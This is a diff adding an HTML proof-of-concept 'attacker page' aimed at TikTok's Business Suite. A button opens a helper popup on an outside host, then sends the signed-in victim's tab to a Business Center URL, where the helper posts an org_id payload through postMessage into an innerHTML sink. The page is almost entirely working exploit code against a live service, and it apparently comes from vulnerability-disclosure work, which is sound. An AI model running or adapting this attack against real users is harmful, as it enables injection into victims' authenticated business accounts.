@@ -1,0 +1,26 @@
+<!doctype html>
+<html>
+<head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>PoC 23568 v7</title>
+<style>body{background:#fff;color:#000;font-family:monospace;font-size:16px;padding:20px} button{font-size:22px;padding:12px 24px} #log{background:#111;color:#0f0;padding:10px;min-height:120px;white-space:pre-wrap}</style></head>
+<body>
+<h2>PoC 23568: postMessage to business.tiktok.com Business Suite (main-app-router-change, org_id innerHTML)</h2>
+<p>Attacker page. Clicking the button opens a helper popup and navigates this tab to business.tiktok.com Business Center (victim must be signed in). The helper then posts the padded org_id payload to this tab.</p>
+<p><button id="run">Run the attack</button></p>
+<div id="log">ready</div>
+<script>
+var HELPER = 'https://tanknight.blog/poc/p/ja5wnjkhgi/bc-23568-helper5.html';
+var log = document.getElementById('log');
+function L(m){ log.textContent += '\n[' + new Date().toISOString() + '] ' + m; }
+document.getElementById('run').onclick = function(){
+  L('button clicked');
+  var w = window.open(HELPER, 'helper23568', 'width=480,height=320');
+  L('helper popup -> ' + (w ? 'opened' : 'blocked'));
+  setTimeout(function(){
+    L('navigating this tab to business.tiktok.com');
+    location.href = 'https://business.tiktok.com/manage/business-suite/content-management?org_id=7725318890581983233';
+  }, 600);
+};
+</script>
+</body>
+</html>
